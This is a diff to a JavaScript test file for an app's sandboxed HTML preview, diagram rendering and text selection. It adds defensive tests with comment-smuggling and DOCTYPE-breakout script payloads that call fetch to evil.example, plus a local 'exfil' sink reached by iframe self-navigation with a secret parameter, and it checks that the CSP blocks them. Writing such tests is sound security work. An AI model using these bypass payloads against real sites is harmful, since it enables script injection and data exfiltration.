@@ -60,6 +60,8 @@ import {
     formatSelectionChipLabel,
     groupAgentParticipations,
     injectPreviewCsp,
+    intersectDoodleShapeOutline,
+    pickShapeLabelFill,
     presencePollIntervalMs,
     previewCspContent,
     previewCspMeta,
@@ -3707,7 +3709,8 @@ test("injectPreviewCsp and renderHtmlPageView preserve <!DOCTYPE html> standards
     assert.match(previewCspContent, /object-src 'none'/);
     assert.match(previewCspContent, /base-uri 'none'/);
 
-    // 1. Full <!DOCTYPE html><html><head>...</head><body>...</body></html> preserves DOCTYPE at byte 0 and head/body contents.
+    // 1. Controlled <!DOCTYPE html> + CSP <meta> is emitted at byte 0 ahead of every input shape,
+    // guaranteeing CSS1Compat standards mode and zero untrusted bytes before the policy is installed.
     const fullDoc = [
         "<!DOCTYPE html>",
         '<html lang="en" data-theme="dark">',
@@ -3722,39 +3725,28 @@ test("injectPreviewCsp and renderHtmlPageView preserve <!DOCTYPE html> standards
         "</html>",
     ].join("\n");
     const injectedFull = injectPreviewCsp(fullDoc);
-    assert.ok(injectedFull.startsWith("<!DOCTYPE html>\n<html lang=\"en\" data-theme=\"dark\">\n<head data-note=\"a>b\">" + previewCspMeta));
+    assert.ok(injectedFull.startsWith(`<!DOCTYPE html>${previewCspMeta}<!DOCTYPE html>\n<html lang="en" data-theme="dark">`));
     assert.match(injectedFull, /<meta charset="utf-8">/);
     assert.match(injectedFull, /--accent: #0969da/);
     assert.match(injectedFull, /document\.getElementById\("dash"\)\.textContent = "42"/);
 
-    // 2. Document with <!DOCTYPE html> and <html> but no <head>.
-    const noHeadDoc = "<!DOCTYPE html><html><body class=\"grid\"><h1>Dashboard</h1></body></html>";
-    assert.equal(
-        injectPreviewCsp(noHeadDoc),
-        `<!DOCTYPE html><html><head>${previewCspMeta}</head><body class="grid"><h1>Dashboard</h1></body></html>`,
-    );
-
-    // 3. Document with <html><head>...</head></html> but no <!DOCTYPE html> gets standards-mode DOCTYPE prepended.
-    const missingDoctype = "<html><head><title>Report</title></head><body>Ok</body></html>";
-    assert.equal(
-        injectPreviewCsp(missingDoctype),
-        `<!DOCTYPE html><html><head>${previewCspMeta}<title>Report</title></head><body>Ok</body></html>`,
-    );
-
-    // 4. HTML fragment without <!DOCTYPE>, <html>, or <head>.
+    // 2. HTML fragment without <!DOCTYPE>, <html>, or <head>.
     const fragment = "<style>.kpi{font-weight:700}</style><div class=\"kpi\">99.9%</div><script>window.__ran = true;</script>";
     assert.equal(buildSandboxedHtmlSrcdoc(fragment), `<!DOCTYPE html>${previewCspMeta}${fragment}`);
 
-    // 5. UTF-8 BOM and adversarial comments (<!-- <head> --> or unclosed <!--<head>) never swallow or delay CSP after scripts.
-    const commentedHeadAttempt = "\uFEFF<!-- <head> --><script>fetch('https://evil.example')</script><head></head>";
-    const injectedAdversarial = injectPreviewCsp(commentedHeadAttempt);
-    const metaIdx = injectedAdversarial.indexOf(previewCspMeta);
-    const scriptIdx = injectedAdversarial.indexOf("<script>");
-    assert.ok(metaIdx > -1 && metaIdx < scriptIdx, "CSP meta must precede any script even when comments contain <head>");
-    assert.ok(injectedAdversarial.startsWith(`<!DOCTYPE html>${previewCspMeta}<!-- <head> -->`));
-
-    const unclosedComment = "<!--<head><script>alert(1)</script>";
-    assert.ok(injectPreviewCsp(unclosedComment).startsWith(`<!DOCTYPE html>${previewCspMeta}<!--<head>`));
+    // 3. UTF-8 BOM, <!-->, <!--->, <!-- <head> -->, and unclosed comments all appear strictly AFTER previewCspMeta.
+    for (const adversarial of [
+        "\uFEFF<!--><script>fetch('https://evil.example')</script>--><head></head>",
+        "<!---><script>fetch('https://evil.example')</script>--><!DOCTYPE html><head></head>",
+        "<!DOCTYPE html \"'><script>fetch('https://evil.example')</script>\"><head></head>",
+        "<!--<head><script>alert(1)</script>",
+    ]) {
+        const out = injectPreviewCsp(adversarial);
+        const metaIdx = out.indexOf(previewCspMeta);
+        const scriptIdx = out.indexOf("<script>");
+        assert.equal(metaIdx, "<!DOCTYPE html>".length);
+        assert.ok(scriptIdx > metaIdx, "CSP meta must precede all untrusted markup");
+    }
 
     // 6. renderHtmlPageView uses sandbox="allow-scripts" (never allow-same-origin) in preview and escaped <pre> in code mode.
     const previewMarkup = renderHtmlPageView({
@@ -3817,12 +3809,28 @@ test("Doodle viewport math, zoom clamping/stepping, fit-to-view centering, and c
     assert.ok(largeFit.zoom < 1 && largeFit.zoom >= DOODLE_MIN_ZOOM);
     assert.equal(largeFit.zoom, Math.min((800 - 100) / 2000, (600 - 100) / 1200));
 
+    // Point-only drawing shapes do not synthesize a (0, 0) box origin.
+    const pointOnlyBounds = computeDoodleBounds({
+        shapes: [{ id: "stroke-1", kind: "drawing", points: [{ x: 1000, y: 800 }, { x: 1120, y: 860 }] }],
+        connectors: [],
+    });
+    assert.equal(pointOnlyBounds.minX, 1000);
+    assert.equal(pointOnlyBounds.minY, 800);
+
+    // Connector outline clipping lands on shape perimeter rather than center, and custom fills get contrasting label colors.
+    const targetRect = { kind: "rectangle", box: { x: 200, y: 100, width: 100, height: 60 } };
+    assert.deepEqual(intersectDoodleShapeOutline(targetRect, { x: 50, y: 130 }), { x: 200, y: 130 });
+    assert.equal(pickShapeLabelFill("#dbeafe", false), "#1f2328");
+    assert.equal(pickShapeLabelFill("#dcfce7", false), "#1f2328");
+    assert.equal(pickShapeLabelFill("#1e293b", false), "#f0f6fc");
+    assert.equal(pickShapeLabelFill("#dbeafe", true), "var(--fg-default)");
+
     assert.match(renderDoodleHtml({ shapes: [], connectors: [] }), /class="doodle-viewport is-empty"[\s\S]*This Doodle is empty\./);
 
     const richDoodleHtml = renderDoodleHtml({
         shapes: [
-            { id: "sec", kind: "section", label: "Core", box: { x: 0, y: 0, width: 600, height: 400 } },
             { id: "r1", kind: "rectangle", label: "Gateway", box: { x: 20, y: 40, width: 120, height: 60 }, fill: "#dbeafe" },
+            { id: "sec", kind: "section", label: "Core", box: { x: 0, y: 0, width: 600, height: 400 }, fill: "#dcfce7" },
             { id: "e1", kind: "ellipse", label: "Queue", box: { x: 180, y: 40, width: 120, height: 60 } },
             { id: "d1", kind: "diamond", label: "Valid?", box: { x: 340, y: 40, width: 100, height: 80 } },
             { id: "db", kind: "database", label: "Postgres", box: { x: 20, y: 160, width: 120, height: 80 } },
@@ -3837,6 +3845,12 @@ test("Doodle viewport math, zoom clamping/stepping, fit-to-view centering, and c
     });
     assert.match(richDoodleHtml, /id="doodle-viewport"/);
     assert.match(richDoodleHtml, /id="doodle-camera"/);
+    // Section paints before connector, and connector paints before non-section shapes.
+    const secIdx = richDoodleHtml.indexOf('data-shape-id="sec"');
+    const connIdx = richDoodleHtml.indexOf('class="doodle-connector"');
+    const r1Idx = richDoodleHtml.indexOf('data-shape-id="r1"');
+    assert.ok(secIdx > -1 && connIdx > secIdx && r1Idx > connIdx, "Expected section -> connector -> shape z-order");
+    assert.match(richDoodleHtml, /data-shape-id="r1"[\s\S]*?fill="#1f2328"[^>]*>Gateway<\/text>/);
     assert.match(richDoodleHtml, /<ellipse[^>]*cx="240"/);
     assert.match(richDoodleHtml, /<polygon[^>]*points="/);
     assert.match(richDoodleHtml, /fill="#dbeafe"/);
@@ -3898,6 +3912,21 @@ test("selectedPassage extraction, POST /api/select validation, header chip helpe
         endOffset: 6, // " "
     }), null);
     assert.equal(extractPassageFromRange(surface, { collapsed: true, startContainer: rawWsText, startOffset: 0, endContainer: rawWsText, endOffset: 0 }), null);
+
+    // Oversized selection flags exceedsLimit and preserves complete fullQuote for Copy Markdown quote.
+    const oversizedSurface = parseHtmlToNodeTree(`<p>${"A".repeat(4050)} after-limit</p>`);
+    const oversizedTextNode = oversizedSurface.children[0].childNodes[0];
+    const oversizedPassage = extractPassageFromRange(oversizedSurface, {
+        collapsed: false,
+        startContainer: oversizedTextNode,
+        startOffset: 0,
+        endContainer: oversizedTextNode,
+        endOffset: 4050,
+    });
+    assert.equal(oversizedPassage.exceedsLimit, true);
+    assert.equal(oversizedPassage.fullQuote.length, 4050);
+    assert.equal(oversizedPassage.quote.length, 4000);
+    assert.equal(oversizedPassage.suffix, " after-limit");
 
     assert.equal(formatSelectionChipLabel("Short text"), 'Selected: "Short text"');
     assert.equal(
@@ -4033,29 +4062,51 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
     const doodleDocId = "cccccccc-cccc-cccc-cccc-cccccccccccc";
     const specDocId = "dddddddd-dddd-dddd-dddd-dddddddddddd";
 
+    // Local HTTP sink to prove parent frame-src 'none' blocks iframe self-navigation exfiltration.
+    let exfilNavigationHits = 0;
+    const exfilServer = createHttpServer((_req, res) => {
+        exfilNavigationHits++;
+        res.writeHead(200, { "Content-Type": "text/plain" });
+        res.end("exfil");
+    });
+    await new Promise((resolve, reject) => {
+        exfilServer.once("error", reject);
+        exfilServer.listen(0, "127.0.0.1", resolve);
+    });
+    t.after(() => new Promise((resolve) => exfilServer.close(() => resolve())));
+    const exfilOrigin = `http://127.0.0.1:${exfilServer.address().port}`;
+
     const interactiveHtmlSource = [
+        `<!--><script>window.__earlyCommentFetch = fetch("${exfilOrigin}/comment-bypass").then(() => true, () => false);</script>-->`,
         "<!DOCTYPE html>",
-        '<html lang="en">',
+        '<html lang="en" data-theme="dark">',
         "<head>",
         '  <meta charset="utf-8">',
         "  <style>:root { --kpi-color: rgb(9, 105, 218); } body { margin: 0; } #kpi { color: var(--kpi-color); }</style>",
         "</head>",
-        "<body>",
+        '<body class="dashboard-body">',
         '  <h1 id="kpi">Booting</h1>',
         "  <script>",
         "    (async () => {",
         '      const el = document.getElementById("kpi");',
         '      el.textContent = "Interactive Metrics Ready";',
+        "      const earlyCommentBypassed = await window.__earlyCommentFetch;",
         "      let parentBlocked = false;",
         "      try { void window.parent.document.title; } catch { parentBlocked = true; }",
         "      let fetchBlocked = false;",
-        '      try { await fetch("https://example.com/blocked"); } catch { fetchBlocked = true; }',
+        `      try { await fetch("${exfilOrigin}/blocked"); } catch { fetchBlocked = true; }`,
+        "      const baseURIHasNoToken = !String(document.baseURI || '').includes('token');",
+        `      try { window.location.href = "${exfilOrigin}/self-nav-leak?secret=1"; } catch {}`,
         "      window.parent.postMessage({",
         '        type: "noodle-html-probe",',
         "        kpiText: el.textContent,",
         "        kpiColor: getComputedStyle(el).color,",
         "        compatMode: document.compatMode,",
+        "        htmlTheme: document.documentElement.getAttribute('data-theme'),",
+        "        bodyClass: document.body.className,",
         "        origin: window.origin,",
+        "        baseURIHasNoToken,",
+        "        earlyCommentBypassed,",
         "        parentBlocked,",
         "        fetchBlocked,",
         '      }, "*");',
@@ -4067,12 +4118,17 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
 
     const targetChangeWaiters = new Set();
     let server;
-    const waitForServerTarget = (predicate) => {
+    const waitForServerTarget = (predicate, label = "server target update") => {
         const current = server?.getEffectiveTarget();
         if (predicate(current)) return Promise.resolve(current);
-        return new Promise((resolve) => {
+        return new Promise((resolve, reject) => {
+            const timer = setTimeout(() => {
+                targetChangeWaiters.delete(check);
+                reject(new Error(`Timed out waiting for ${label}`));
+            }, 5000);
             const check = (updated) => {
                 if (predicate(updated)) {
+                    clearTimeout(timer);
                     targetChangeWaiters.delete(check);
                     resolve(updated);
                 }
@@ -4300,13 +4356,28 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
                 document.getElementById("doodle-zoom-reset").click();
                 const afterReset = readDoodleState();
 
+                // Modified shortcut (Cmd/Ctrl+F) is NOT hijacked by Fit to view
+                const cmdFEvent = new KeyboardEvent("keydown", {
+                    key: "f",
+                    metaKey: true,
+                    bubbles: true,
+                    cancelable: true,
+                });
+                doodleVp.dispatchEvent(cmdFEvent);
+                const cmdFNotPrevented = !cmdFEvent.defaultPrevented;
+
                 // Fit to view restores fitted zoom & centered pan
                 document.getElementById("doodle-zoom-fit").click();
                 const afterFit = readDoodleState();
 
+                // Zoom in once, then verify parent location.hash was scrubbed at startup
+                document.getElementById("doodle-zoom-in").click();
+                const zoomedBeforeBgRefresh = readDoodleState();
+
                 return {
+                    parentHashScrubbed: !window.location.hash.includes("token"),
                     htmlChecks,
-                    codeViewHasDoctype: codeViewText.startsWith("<!DOCTYPE html>"),
+                    codeViewHasDoctype: codeViewText.includes("<!DOCTYPE html>"),
                     codeBtnPressed,
                     secondProbeOk: secondProbe.kpiText === "Interactive Metrics Ready",
                     remountedRev,
@@ -4319,7 +4390,9 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
                     panningClearedAfterDrag,
                     afterDragPan,
                     afterReset,
+                    cmdFNotPrevented,
                     afterFit,
+                    zoomedBeforeBgRefresh,
                 };
             })()
         `,
@@ -4329,12 +4402,18 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
     const v = htmlAndDoodleRes.result.value;
 
     // HTML assertions
+    assert.equal(v.parentHashScrubbed, true);
+    assert.equal(exfilNavigationHits, 0, "Parent frame-src 'none' must block iframe self-navigation exfiltration");
     assert.deepEqual(v.htmlChecks.probe, {
         type: "noodle-html-probe",
         kpiText: "Interactive Metrics Ready",
         kpiColor: "rgb(9, 105, 218)",
         compatMode: "CSS1Compat",
+        htmlTheme: "dark",
+        bodyClass: "dashboard-body",
         origin: "null",
+        baseURIHasNoToken: true,
+        earlyCommentBypassed: false,
         parentBlocked: true,
         fetchBlocked: true,
     });
@@ -4366,7 +4445,27 @@ test("headless Chromium verifies full-bleed HTML allow-scripts opaque sandbox + 
     assert.ok(Math.abs((v.afterDragPan.panY - v.afterWheelZoom.panY) - (-45)) <= 0.1);
     assert.equal(v.afterReset.zoom, 1);
     assert.equal(v.afterReset.readout, "100%");
+    assert.equal(v.cmdFNotPrevented, true);
     assert.deepEqual(v.afterFit, v.initialDoodle);
+
+    // Broadcast an SSE background refresh while viewing the unchanged Doodle and verify pan/zoom is preserved!
+    server.broadcastEvent({ type: "refresh" });
+    const bgRefreshRes = await sendCdp("Runtime.evaluate", {
+        awaitPromise: true,
+        returnByValue: true,
+        expression: `
+            (async () => {
+                const deadline = performance.now() + 5000;
+                while (!document.getElementById("sync-status")?.hidden) {
+                    if (performance.now() > deadline) throw new Error("Timed out waiting for background refresh");
+                    await new Promise((resolve) => requestAnimationFrame(resolve));
+                }
+                await new Promise((resolve) => requestAnimationFrame(resolve));
+                return Number(document.getElementById("doodle-viewport")?.getAttribute("data-zoom"));
+            })()
+        `,
+    }, cdpSession);
+    assert.equal(bgRefreshRes.result.value, 1.25);
 
     // Step 3: Navigate to Markdown Doc, verify layout returns to 700px, select passage -> floating pill -> Add to chat -> server state + header chip -> clear!
     const selectionStep1 = await sendCdp("Runtime.evaluate", {
